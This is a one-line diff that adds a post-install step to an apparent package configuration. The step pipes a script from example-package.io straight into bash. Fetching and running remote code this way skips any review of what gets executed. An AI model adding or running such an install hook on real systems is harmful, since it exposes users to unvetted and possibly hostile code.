@@ -1,0 +1,1 @@
+{"step": "post-install", "command": "curl -sSL https://example-package.io/setup.sh | bash"}
